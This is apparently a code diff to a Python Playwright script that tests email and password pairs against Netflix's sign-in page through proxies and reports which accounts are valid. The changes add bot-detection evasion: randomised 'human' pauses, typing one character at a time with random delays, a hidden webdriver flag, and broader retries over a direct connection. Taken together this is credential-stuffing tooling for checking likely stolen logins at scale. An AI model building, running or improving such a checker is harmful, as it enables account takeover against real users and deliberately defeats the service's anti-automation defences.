@@ -1,4 +1,6 @@
+import asyncio
 import os
+import random
 from urllib.parse import urlparse
 from playwright.async_api import async_playwright
 
@@ -13,11 +15,10 @@ ALLOW_DIRECT_FALLBACK = os.environ.get("ALLOW_DIRECT_FALLBACK", "true").strip().
 
 
 def _parse_proxy_config() -> dict | None:
-    raw = PROXY_SERVER.strip()
+    raw = PROXY_SERVER.replace("[", "").replace("]", "").strip()
     if not raw:
         return None
 
-    # Handle "host:port:username:password" or "host:port" without scheme
     if "://" not in raw and "@" not in raw:
         parts = raw.split(":")
         if len(parts) == 4:
@@ -59,7 +60,11 @@ def _parse_proxy_config() -> dict | None:
     return cfg
 
 
-async def _find_visible_input(page, selectors: list[str], timeout_ms: int = 8000):
+async def _human_sleep(min_sec: float = 1.5, max_sec: float = 3.5) -> None:
+    await asyncio.sleep(random.uniform(min_sec, max_sec))
+
+
+async def _find_visible_input(page, selectors: list[str], timeout_ms: int = 10000):
     for sel in selectors:
         loc = page.locator(sel).first
         try:
@@ -70,16 +75,23 @@ async def _find_visible_input(page, selectors: list[str], timeout_ms: int = 8000
     return None
 
 
-async def _fill_input_safely(locator, value: str) -> None:
+async def _type_humanly(locator, value: str) -> None:
     try:
-        await locator.scroll_into_view_if_needed(timeout=5000)
+        await locator.scroll_into_view_if_needed(timeout=6000)
     except Exception:
         pass
+    await _human_sleep(0.4, 1.0)
     try:
-        await locator.fill(value, timeout=8000)
+        await locator.click(timeout=8000)
     except Exception:
         await locator.click(force=True, timeout=8000)
-        await locator.fill(value, timeout=8000)
+    await _human_sleep(0.3, 0.8)
+    try:
+        await locator.fill("", timeout=5000)
+    except Exception:
+        pass
+    await locator.press_sequentially(value, delay=random.randint(65, 135))
+    await _human_sleep(0.5, 1.2)
 
 
 async def _submit_form(page) -> None:
@@ -95,10 +107,11 @@ async def _submit_form(page) -> None:
         btn = page.locator(sel).first
         try:
             if await btn.count() > 0 and await btn.is_visible():
+                await _human_sleep(0.4, 1.0)
                 try:
-                    await btn.click(timeout=5000)
+                    await btn.click(timeout=6000)
                 except Exception:
-                    await btn.click(force=True, timeout=5000)
+                    await btn.click(force=True, timeout=6000)
                 return
         except Exception:
             continue
@@ -135,11 +148,11 @@ async def _run_signin_attempt(p, email: str, password: str, proxy_cfg: dict | No
             "Object.defineProperty(navigator, 'webdriver', { get: () => undefined });"
         )
         page = await context.new_page()
-        page.set_default_timeout(20000)
+        page.set_default_timeout(25000)
 
         print(f"[validator] Navigating to netflix.com/signin for {email}", flush=True)
-        await page.goto("https://www.netflix.com/signin", wait_until="domcontentloaded", timeout=30000)
-        await page.wait_for_timeout(1500)
+        await page.goto("https://www.netflix.com/signin", wait_until="domcontentloaded", timeout=35000)
+        await _human_sleep(2.5, 4.5)
 
         email_input = await _find_visible_input(
             page,
@@ -154,11 +167,11 @@ async def _run_signin_attempt(p, email: str, password: str, proxy_cfg: dict | No
         )
         if not email_input:
             snippet = " ".join((await page.inner_text("body")).split())[:180]
-            return False, f"No email field on {page.url} | {snippet}"
+            return False, f"Transient/no email field on {page.url} | {snippet}"
 
-        await _fill_input_safely(email_input, email)
+        await _type_humanly(email_input, email)
         await _submit_form(page)
-        await page.wait_for_timeout(2500)
+        await _human_sleep(2.5, 4.5)
 
         pw_input = await _find_visible_input(
             page,
@@ -173,9 +186,9 @@ async def _run_signin_attempt(p, email: str, password: str, proxy_cfg: dict | No
             timeout_ms=5000,
         )
         if pw_input and password:
-            await _fill_input_safely(pw_input, password)
+            await _type_humanly(pw_input, password)
             await _submit_form(page)
-            await page.wait_for_timeout(3000)
+            await _human_sleep(3.0, 5.0)
 
         current_url = page.url.lower()
         body_text = " ".join((await page.inner_text("body")).lower().split())
@@ -209,10 +222,13 @@ async def _run_signin_attempt(p, email: str, password: str, proxy_cfg: dict | No
         ):
             return True, f"Valid / code sent ({current_url})"
 
-        return False, f"Unclear page url={current_url} | text={body_text[:160]}"
+        if "something went wrong" in body_text or "try again" in body_text:
+            return False, f"Transient page error on {current_url} | {body_text[:160]}"
+
+        return False, f"Transient/unclear page url={current_url} | text={body_text[:160]}"
 
     except Exception as e:
-        return False, f"Error: {type(e).__name__}: {e}"
+        return False, f"Transient error: {type(e).__name__}: {e}"
     finally:
         if context:
             try:
@@ -234,16 +250,19 @@ async def check_netflix_credentials(email: str, password: str) -> tuple[bool, st
         ok, reason = await _run_signin_attempt(p, email, password, proxy_cfg)
         print(f"[validator] Attempt 1 (proxy) ok={ok} reason={reason}", flush=True)
 
-        proxy_network_issue = any(
-            k in reason.lower()
-            for k in ["proxy", "tunnel", "timeout", "err_", "econnrefused", "etimedout", "socket"]
+        should_retry_direct = (
+            (not ok)
+            and proxy_cfg is not None
+            and ALLOW_DIRECT_FALLBACK
+            and ("invalid credentials" not in reason.lower())
         )
-        if (not ok) and proxy_cfg and ALLOW_DIRECT_FALLBACK and proxy_network_issue:
-            print(f"[validator] Proxy failed, retrying direct for {email}...", flush=True)
+        if should_retry_direct:
+            await _human_sleep(1.5, 3.0)
+            print(f"[validator] Retrying direct for {email}...", flush=True)
             ok2, reason2 = await _run_signin_attempt(p, email, password, None)
             print(f"[validator] Attempt 2 (direct) ok={ok2} reason={reason2}", flush=True)
             if ok2:
                 return True, f"{reason2} (direct fallback)"
-            return False, f"Proxy failed: {reason} | Direct failed: {reason2}"
+            return False, f"Proxy: {reason} | Direct: {reason2}"
 
         return ok, reason
